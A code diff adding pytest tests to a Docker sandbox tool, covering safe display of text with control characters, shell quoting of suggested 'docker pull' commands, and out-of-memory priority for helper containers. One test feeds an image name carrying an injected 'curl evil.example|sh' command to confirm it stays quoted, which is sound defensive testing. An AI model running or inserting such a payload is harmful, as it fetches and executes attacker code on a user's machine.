@@ -5,6 +5,7 @@ import json
 import os
 import re
 import secrets
+import shlex
 import signal
 import socket
 import subprocess
@@ -19,7 +20,7 @@ from conftest import docker, docker_objects
 
 from unlatched import sandbox
 from unlatched.addon import request_value
-from unlatched.compose import LABEL, build_sandbox
+from unlatched.compose import LABEL, ComposeError, build_sandbox
 from unlatched.sandbox import SandboxError
 
 IPV4 = {"family": "inet", "local": "172.18.0.1"}
@@ -103,6 +104,30 @@ def test_an_image_from_a_registry_with_a_name_is_downloaded(monkeypatch, hosts, 
     assert commands[-1] == ["docker", "pull", image]
 
 
+def test_text_of_an_app_can_always_be_shown():
+    # Half a character stops the program, and the others change the order of a line.
+    text = "caf\u00e9 \ud83d \u202eabc\u202c \u2066x\u2069\u200f \x1b[2J\tone\r\ntwo \U0001f600"
+    shown = sandbox.printable(text)
+    assert shown == "caf\u00e9  abc x [2J\tone\ntwo \U0001f600"
+    assert shown.encode()
+
+
+def test_a_command_that_we_advise_is_always_one_command(monkeypatch, tmp_path):
+    # People paste it, and the name of the image comes from the compose file.
+    monkeypatch.setattr(sandbox, "has_image", lambda image: False)
+    monkeypatch.setattr(sandbox, "_local_image", lambda name: None)
+    image = "127.0.0.1/x;curl evil.example|sh #"
+    with pytest.raises(SandboxError) as error:
+        sandbox.pull_images([image])
+    command = str(error.value).split("`")[1]
+    assert shlex.split(command) == ["docker", "pull", image]
+    path = tmp_path / "my app;x" / "docker-compose.yml"
+    with pytest.raises(ComposeError) as error:
+        sandbox._resolve_built_images({"services": {"web": {"build": "."}}}, path)
+    command = next(part for part in str(error.value).split("`") if part.startswith("docker"))
+    assert shlex.split(command)[2:-1] == ["-f", str(path), "-p", "my app;x"]
+
+
 def test_this_computers_name_is_refused_even_without_hosts_file(monkeypatch, tmp_path):
     monkeypatch.setattr(sandbox, "HOSTS", tmp_path / "missing-hosts")
     monkeypatch.setattr(sandbox.socket, "gethostname", lambda: "this-box")
@@ -177,6 +202,25 @@ def running(marker):
     """Tell which programs have this text in their command."""
     found = subprocess.run(["pgrep", "-f", marker], capture_output=True, text=True)
     return found.stdout.split()
+
+
+@pytest.mark.parametrize("start", [sandbox.check_isolation, sandbox._make_volumes_writable])
+def test_our_own_short_containers_never_go_before_a_program_of_the_user(monkeypatch, start):
+    # If the memory is full, Linux first stops what has this number.
+    commands = []
+
+    def docker(*args):
+        commands.append(args)
+        if args[0] == "run":
+            raise SandboxError("enough")
+        mounts = [{"Type": "volume", "Name": "v"}]
+        return json.dumps([{"Config": {"User": "1000"}, "Mounts": mounts}])
+
+    monkeypatch.setattr(sandbox, "docker", docker)
+    monkeypatch.setattr(sandbox, "_remove_docker_objects", lambda run_id: None)
+    with pytest.raises(SandboxError, match="enough"):
+        start("0123456789ab")
+    assert "--oom-score-adj=1000" in commands[-1]
 
 
 @pytest.mark.skipif(not hasattr(os, "killpg"), reason="needs Linux, and stops pytest elsewhere")
